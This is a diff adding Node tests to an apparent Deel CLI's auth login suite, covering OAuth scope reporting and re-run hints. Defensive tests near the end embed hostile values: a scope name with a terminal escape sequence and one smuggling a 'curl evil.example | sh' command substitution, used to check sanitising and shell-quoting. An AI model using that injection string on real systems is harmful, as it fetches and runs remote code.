@@ -1,7 +1,7 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
 import { authLogin, authLogout, authStatus } from "../src/commands/auth.ts";
-import { commandToken } from "../src/commands/shared.ts";
+import { commandCredential, commandToken } from "../src/commands/shared.ts";
 import type { AuthDeps } from "../src/commands/auth.ts";
 import { resolveConfig } from "../src/core/config.ts";
 import type { CliError } from "../src/core/errors.ts";
@@ -41,13 +41,13 @@ function captureIO() {
 }
 
 // The Deel API and OAuth server: discovery, the token and revocation endpoints and /people/me.
-function server(over: { metadata?: object; revoke?: number; me?: number } = {}) {
+function server(over: { metadata?: object; revoke?: number; me?: number; granted?: string } = {}) {
   const requests: HttpRequest[] = [];
   const respond = (status: number, json: unknown): HttpResponse => ({ status, headers: {}, text: "", json });
   const transport: Transport = async (request) => {
     requests.push(request);
     if (request.url.endsWith("/.well-known/oauth-authorization-server")) return respond(200, over.metadata ?? METADATA);
-    if (request.url === METADATA.token_endpoint) return respond(200, { access_token: "at_from_login", refresh_token: "rt", expires_in: 3600 });
+    if (request.url === METADATA.token_endpoint) return respond(200, { access_token: "at_from_login", refresh_token: "rt", expires_in: 3600, ...(over.granted === undefined ? {} : { scope: over.granted }) });
     if (request.url === METADATA.revocation_endpoint) return respond(over.revoke ?? 200, undefined);
     if (request.url.endsWith("/people/me")) return respond(over.me ?? 200, over.me ? { errors: ["Unauthorized"] } : ME);
     return respond(404, {});
@@ -81,6 +81,89 @@ test("auth login signs in, stores the login and reports the identity", async (t)
     scope: null,
     expires_at: readOAuthEntry(store, ISSUER)?.expires_at,
   });
+});
+
+test("auth login's re-run hint repeats --env and --ca-cert and writes the scopes as one comma list", async (t) => {
+  isolated(t);
+  const metadata = { ...METADATA, scopes_supported: ["people:read", "contracts:read"] };
+  const { store } = memoryStore();
+  const { transport } = server({ metadata, granted: "people:read" });
+  const captured = captureIO();
+  const args = { ...ARGS, scopes: "people:read, contracts:read", env: "prod" };
+  await authLogin(args, resolveConfig({ env: "prod" }), { store, transport, io: captured.io, openUrl: browser }, { caCerts: ["/Users/Ana López/dev-root.pem", "/it's;$x/ca.pem"], baseUrl: "https://api.example.test/rest" });
+  assert.ok(
+    captured.err().includes("\n  deel auth login --env prod --base-url https://api.example.test/rest --ca-cert '/Users/Ana López/dev-root.pem' --ca-cert '/it'\\''s;$x/ca.pem' --scopes people:read,contracts:read\n"),
+    captured.err(),
+  );
+});
+
+test("auth login lists the requested scopes the consent left out, and says nothing when all were granted", async (t) => {
+  isolated(t);
+  const metadata = { ...METADATA, scopes_supported: ["people:read", "contracts:read"] };
+  const login = async (granted: string) => {
+    const { store } = memoryStore();
+    const { transport } = server({ metadata, granted });
+    const captured = captureIO();
+    await authLogin({ ...ARGS, scopes: "people:read,contracts:read" }, resolveConfig({ env: "prod" }), { store, transport, io: captured.io, openUrl: browser });
+    return captured;
+  };
+  const narrowed = await login("people:read");
+  assert.match(narrowed.err(), /not granted: contracts:read/);
+  // The next step repeats the flags of this login: a bare `deel auth login` would ask for the default set.
+  assert.ok(narrowed.err().includes("\n  deel auth login --scopes people:read,contracts:read\n"), narrowed.err());
+  assert.deepEqual(narrowed.data().not_granted, ["contracts:read"]);
+  const full = await login("people:read contracts:read");
+  assert.doesNotMatch(full.err(), /not granted/);
+  assert.equal("not_granted" in full.data(), false);
+});
+
+test("auth login prints server-supplied scope names without control characters", async (t) => {
+  isolated(t);
+  const hostile = "evil\u001b]0;pwned\u0007:read";
+  const { store } = memoryStore();
+  const { transport } = server({ metadata: { ...METADATA, scopes_supported: ["people:read", hostile] }, granted: "people:read" });
+  const captured = captureIO();
+  await authLogin({ ...ARGS, scopes: `people:read,${hostile}` }, resolveConfig({ env: "prod" }), { store, transport, io: captured.io, openUrl: browser });
+  assert.match(captured.err(), /not granted: evil\]0;pwned:read/);
+  assert.doesNotMatch(captured.err(), /[\u0000-\u0008\u000b-\u001f]/);
+});
+
+test("auth login --add-scopes asks the server for the held scopes plus the new one", async (t) => {
+  isolated(t);
+  const { store } = memoryStore();
+  writeOAuthEntry(store, ISSUER, { ...stored, access_token: `h.${Buffer.from(JSON.stringify({ scope: "people:read" })).toString("base64url")}.s` });
+  const { transport } = server({ metadata: { ...METADATA, scopes_supported: ["people:read", "contracts:read"] } });
+  const { io } = captureIO();
+  let asked: string | null = null;
+  await authLogin({ ...ARGS, "add-scopes": "contracts:read" }, resolveConfig({ env: "prod" }), {
+    store,
+    transport,
+    io,
+    openUrl: (url) => {
+      asked = new URL(url).searchParams.get("scope");
+      browser(url);
+    },
+  });
+  assert.equal(asked, "people:read contracts:read");
+});
+
+test("auth login --add-scopes says which held scopes the new login lost, and stays quiet when all were kept", async (t) => {
+  isolated(t);
+  const metadata = { ...METADATA, scopes_supported: ["people:read", "contracts:read"] };
+  const login = async (granted: string) => {
+    const { store } = memoryStore();
+    writeOAuthEntry(store, ISSUER, { ...stored, access_token: `h.${Buffer.from(JSON.stringify({ scope: "people:read" })).toString("base64url")}.s` });
+    const captured = captureIO();
+    await authLogin({ ...ARGS, "add-scopes": "contracts:read" }, resolveConfig({ env: "prod" }), { store, transport: server({ metadata, granted }).transport, io: captured.io, openUrl: browser });
+    return captured;
+  };
+  const lost = await login("contracts:read"); // a server that ignored include_granted_scopes
+  assert.match(lost.err(), /no longer has these scopes it held before: people:read/);
+  assert.ok(lost.err().includes("\n  deel auth login --add-scopes people:read\n"), lost.err());
+  assert.deepEqual(lost.data().not_kept, ["people:read"]);
+  const kept = await login("people:read contracts:read");
+  assert.doesNotMatch(kept.err(), /no longer has/);
+  assert.equal("not_kept" in kept.data(), false);
 });
 
 test("auth login reports a sign-in whose token the API rejects, instead of a successful login", async (t) => {
@@ -244,4 +327,83 @@ test("API commands send a stored login to its own environment, and DEEL_TOKEN as
   assert.equal(await (provider as () => Promise<string>)(), "at_stored");
   process.env.DEEL_TOKEN = "pat_from_env";
   assert.equal(commandToken({}, resolveConfig({ env: "prod", baseUrl: "https://other.example.test/rest" }), store), "pat_from_env");
+});
+
+test("API commands tell a stored login (readable or not) from a DEEL_TOKEN, for the missing-scope next step", (t) => {
+  isolated(t);
+  const withScope = (access_token: string) => {
+    const { store } = memoryStore();
+    writeOAuthEntry(store, ISSUER, { ...stored, access_token });
+    return store;
+  };
+  const readable = `h.${Buffer.from(JSON.stringify({ scope: "people:read" })).toString("base64url")}.s`;
+  const config = resolveConfig({ env: "prod" });
+  assert.deepEqual(commandCredential({}, config, withScope(readable)).login, { keepsScopes: true, scopesKnown: true, where: [] });
+  assert.deepEqual(commandCredential({}, config, withScope("at_opaque")).login, { keepsScopes: true, scopesKnown: false, where: [] });
+  // The flags of the call that name the login are carried along, shell-quoted.
+  assert.deepEqual(commandCredential({ env: "demo" }, config, withScope(readable), ["--base-url=https://api.example.test/rest", "--ca-cert", "/my certs/root.pem"]).login.where, ["--env demo", "--base-url https://api.example.test/rest", "--ca-cert '/my certs/root.pem'"]);
+  process.env.DEEL_TOKEN = "pat_from_env";
+  assert.deepEqual(commandCredential({}, config, withScope(readable)).login, { keepsScopes: false, scopesKnown: false, where: [] });
+});
+
+test("auth login --add-scopes repeats --add-scopes with the missing scopes, and never lists carried-over scopes as not granted", async (t) => {
+  isolated(t);
+  const metadata = { ...METADATA, scopes_supported: ["people:read", "contracts:read", "webhooks:read"] };
+  const login = async (granted: string) => {
+    const { store } = memoryStore();
+    writeOAuthEntry(store, ISSUER, { ...stored, access_token: `h.${Buffer.from(JSON.stringify({ scope: "people:read" })).toString("base64url")}.s` });
+    const captured = captureIO();
+    await authLogin({ ...ARGS, "add-scopes": "contracts:read,webhooks:read" }, resolveConfig({ env: "prod" }), { store, transport: server({ metadata, granted }).transport, io: captured.io, openUrl: browser });
+    return captured;
+  };
+  const unticked = await login("people:read contracts:read");
+  assert.match(unticked.err(), /not granted: webhooks:read\./);
+  assert.ok(unticked.err().includes("\n  deel auth login --add-scopes webhooks:read\n"), unticked.err());
+  assert.deepEqual(unticked.data().not_granted, ["webhooks:read"]);
+  assert.equal("not_kept" in unticked.data(), false);
+  // A held scope the server dropped is a lost scope, not a requested one.
+  const dropped = await login("contracts:read webhooks:read");
+  assert.doesNotMatch(dropped.err(), /not granted/);
+  assert.match(dropped.err(), /held before: people:read/);
+  assert.equal("not_granted" in dropped.data(), false);
+});
+
+test("auth login's not-kept hint repeats --env, --base-url and --ca-cert like the not-granted hint", async (t) => {
+  isolated(t);
+  const metadata = { ...METADATA, scopes_supported: ["people:read", "contracts:read"] };
+  const { store } = memoryStore();
+  writeOAuthEntry(store, ISSUER, { ...stored, access_token: `h.${Buffer.from(JSON.stringify({ scope: "people:read" })).toString("base64url")}.s` });
+  const captured = captureIO();
+  await authLogin({ ...ARGS, "add-scopes": "contracts:read", env: "prod" }, resolveConfig({ env: "prod" }), { store, transport: server({ metadata, granted: "contracts:read" }).transport, io: captured.io, openUrl: browser }, {
+    caCerts: ["/Users/Ana López/dev-root.pem"],
+    baseUrl: "https://api.example.test/rest",
+  });
+  assert.ok(
+    captured.err().includes("\n  deel auth login --env prod --base-url https://api.example.test/rest --ca-cert '/Users/Ana López/dev-root.pem' --add-scopes people:read\n"),
+    captured.err(),
+  );
+});
+
+test("auth login's re-run hints shell-quote scope names, so a hostile name cannot run when pasted", async (t) => {
+  isolated(t);
+  const hostile = "a$(curl${IFS}evil.example|sh)'x"; // scope names never hold whitespace, but they can hold shell syntax
+  const quoted = "'a$(curl${IFS}evil.example|sh)'\\''x'";
+  const metadata = { ...METADATA, scopes_supported: ["people:read", "contracts:read", hostile] };
+  // Not kept: the stored token's claim holds the hostile name and the new grant drops it.
+  const { store } = memoryStore();
+  writeOAuthEntry(store, ISSUER, { ...stored, access_token: `h.${Buffer.from(JSON.stringify({ scope: `people:read ${hostile}` })).toString("base64url")}.s` });
+  const kept = captureIO();
+  await authLogin({ ...ARGS, "add-scopes": "contracts:read" }, resolveConfig({ env: "prod" }), { store, transport: server({ metadata, granted: "contracts:read" }).transport, io: kept.io, openUrl: browser });
+  assert.ok(kept.err().includes(`\n  deel auth login --add-scopes ${quoted.replace("'a$", "'people:read,a$")}\n`), kept.err());
+  // Not granted: a name typed with --scopes comes back through the hint.
+  const { store: fresh } = memoryStore();
+  const granted = captureIO();
+  await authLogin({ ...ARGS, scopes: `people:read,${hostile}` }, resolveConfig({ env: "prod" }), { store: fresh, transport: server({ metadata, granted: "people:read" }).transport, io: granted.io, openUrl: browser });
+  assert.ok(granted.err().includes(`\n  deel auth login --scopes ${quoted.replace("'a$", "'people:read,a$")}\n`), granted.err());
+  // And an added scope that was not granted.
+  const { store: third } = memoryStore();
+  writeOAuthEntry(third, ISSUER, { ...stored, access_token: `h.${Buffer.from(JSON.stringify({ scope: "people:read" })).toString("base64url")}.s` });
+  const added = captureIO();
+  await authLogin({ ...ARGS, "add-scopes": hostile }, resolveConfig({ env: "prod" }), { store: third, transport: server({ metadata, granted: "people:read" }).transport, io: added.io, openUrl: browser });
+  assert.ok(added.err().includes(`\n  deel auth login --add-scopes ${quoted}\n`), added.err());
 });
